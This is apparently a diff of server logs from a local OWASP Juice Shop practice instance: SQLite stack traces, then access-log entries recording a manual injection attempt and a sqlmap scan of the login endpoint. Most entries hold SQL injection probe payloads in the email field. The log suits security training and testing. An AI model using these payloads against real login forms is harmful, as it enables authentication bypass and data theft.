+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Error
+    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)
+    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50
+    at new Promise (<anonymous>)
+    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)
+    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+172.18.0.1 - - [11/Dec/2026:10:00:46 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "-" "curl/8.21.0" rbody="{\x22email\x22:\x22a\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:19 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "-" "curl/8.21.0" rbody="{\x22email\x22:\x22a OR 1=1--\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:44 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:44 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x228650\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:44 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22)(((.),'.\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:45 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'fEFlzc<'\x5C\x22>)efVhXl\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:45 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22) AND 9381=5015-- SxJh\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:45 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22) AND 1616=1616-- QdHN\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:45 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22') AND 2075=4988-- SLLh\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:45 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22') AND 1616=1616-- qrpL\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:46 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' AND 2470=2338-- buKR\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:46 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' AND 1616=1616-- UMhl\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:46 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22 AND 7230=6065-- SsXw\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:46 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22 AND 1616=1616-- XYUX\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:46 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22) AND 1635=4988 AND (5499=5499\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:46 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22) AND 1616=1616 AND (4419=4419\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:47 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22)) AND 5667=7563 AND ((2126=2126\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:47 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22)) AND 1616=1616 AND ((3659=3659\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:47 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22))) AND 8992=4469 AND (((9958=9958\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:47 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22))) AND 1616=1616 AND (((7261=7261\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:47 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22 AND 4358=5515\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:47 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22 AND 1616=1616\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:48 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22') AND 1882=3306 AND ('MIKT'='MIKT\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:48 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22') AND 1616=1616 AND ('GmaL'='GmaL\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:48 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22')) AND 1405=7403 AND (('oTQW'='oTQW\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:48 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22')) AND 1616=1616 AND (('QyTb'='QyTb\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:48 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'))) AND 3273=7776 AND ((('ogEj'='ogEj\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:48 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'))) AND 1616=1616 AND ((('QxdR'='QxdR\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:49 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' AND 3856=5714 AND 'AZUQ'='AZUQ\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:49 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' AND 1616=1616 AND 'TYnD'='TYnD\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:49 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22') AND 4180=4076 AND ('MNLK' LIKE 'MNLK\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:49 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22') AND 1616=1616 AND ('TuJf' LIKE 'TuJf\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:49 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22')) AND 7933=4019 AND (('zNcJ' LIKE 'zNcJ\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:49 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22')) AND 1616=1616 AND (('bCPs' LIKE 'bCPs\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:50 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'))) AND 8673=3167 AND ((('beWB' LIKE 'beWB\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:51 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'))) AND 1616=1616 AND ((('rSns' LIKE 'rSns\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:51 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22%' AND 5942=3832 AND 'hlYY%'='hlYY\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:51 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22%' AND 1616=1616 AND 'zSOV%'='zSOV\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:51 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' AND 6214=9173 AND 'BuzR' LIKE 'BuzR\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:51 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' AND 1616=1616 AND 'vAGl' LIKE 'vAGl\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:52 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22) AND 3982=4928 AND (\x5C\x22eBNQ\x5C\x22=\x5C\x22eBNQ\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:52 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22) AND 1616=1616 AND (\x5C\x22Mbjc\x5C\x22=\x5C\x22Mbjc\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:52 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22)) AND 8748=2820 AND ((\x5C\x22zzJs\x5C\x22=\x5C\x22zzJs\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:52 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22)) AND 1616=1616 AND ((\x5C\x22HRVB\x5C\x22=\x5C\x22HRVB\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:52 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22))) AND 8413=6716 AND (((\x5C\x22Wowx\x5C\x22=\x5C\x22Wowx\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:52 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22))) AND 1616=1616 AND (((\x5C\x22aYwP\x5C\x22=\x5C\x22aYwP\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:53 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22 AND 7413=8818 AND \x5C\x22ScjW\x5C\x22=\x5C\x22ScjW\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:53 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22 AND 1616=1616 AND \x5C\x22xPzo\x5C\x22=\x5C\x22xPzo\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:53 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22) AND 7194=9741 AND (\x5C\x22CJKU\x5C\x22 LIKE \x5C\x22CJKU\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:53 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22) AND 1616=1616 AND (\x5C\x22ObUE\x5C\x22 LIKE \x5C\x22ObUE\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:54 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22)) AND 6267=8980 AND ((\x5C\x22nyIe\x5C\x22 LIKE \x5C\x22nyIe\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:54 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22)) AND 1616=1616 AND ((\x5C\x22GkfQ\x5C\x22 LIKE \x5C\x22GkfQ\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:54 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22))) AND 2602=1337 AND (((\x5C\x22JlsJ\x5C\x22 LIKE \x5C\x22JlsJ\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:54 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22))) AND 1616=1616 AND (((\x5C\x22jpZC\x5C\x22 LIKE \x5C\x22jpZC\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:54 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22 AND 3827=2109 AND \x5C\x22jwTz\x5C\x22 LIKE \x5C\x22jwTz\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:54 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22 AND 1616=1616 AND \x5C\x22LpbR\x5C\x22 LIKE \x5C\x22LpbR\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:54 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22 AND 9594=3319-- HjmS\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:55 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22 AND 1616=1616-- EzqZ\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:55 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22 AND 5310=3142# rZUg\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:55 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22 AND 1616=1616# IPcN\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:55 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' AND 3710=3627 OR 'akth'='GtMh\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:55 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' AND 1616=1616 OR 'kVNK'='oYEk\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:55 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22') WHERE 5413=5413 AND 9048=7980-- yvql\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:56 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22') WHERE 5135=5135 AND 1616=1616-- JRtL\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:56 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22) WHERE 7276=7276 AND 6875=4051-- MRCi\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:56 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22) WHERE 4396=4396 AND 1616=1616-- ojkm\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:56 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' WHERE 8028=8028 AND 1129=8395-- uOIW\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:56 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22' WHERE 2558=2558 AND 1616=1616-- kpoU\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:56 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22 WHERE 9713=9713 AND 4288=3999-- sSwV\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:57 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22\x5C\x22 WHERE 3149=3149 AND 1616=1616-- ZpQc\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:57 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22 WHERE 3360=3360 AND 4474=4176-- CGZV\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:57 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22 WHERE 9085=9085 AND 1616=1616-- XAAA\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:57 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'||(SELECT LYAG WHERE 7955=7955 AND 9292=6101)||'\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:57 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'||(SELECT VIMn WHERE 5263=5263 AND 1616=1616)||'\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:58 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'||(SELECT eHOh FROM DUAL WHERE 5288=5288 AND 6762=3992)||'\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:58 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'||(SELECT zogx FROM DUAL WHERE 5016=5016 AND 1616=1616)||'\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:58 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'+(SELECT rjLP WHERE 1505=1505 AND 9016=8078)+'\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:58 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22'+(SELECT XiRm WHERE 9315=9315 AND 1616=1616)+'\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:58 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22')) AS VRLo WHERE 5322=5322 AND 5546=3786-- OdBw\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:58 +0000] "POST /rest/user/login HTTP/1.1" 500 682 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22')) AS MNXj WHERE 1094=1094 AND 1616=1616-- XsHY\x22,\x22password\x22:\x22a\x22}"
+172.18.0.1 - - [11/Dec/2026:10:02:58 +0000] "POST /rest/user/login HTTP/1.1" 401 26 "http://localhost:3000/rest/user/login" "sqlmap/1.10.9#stable (https://sqlmap.org)" rbody="{\x22email\x22:\x22)) AS hitm WHERE 1181=1181 AND 1432=3715-- BBAy\x22,\x22password\x22:\x22a\x22}"
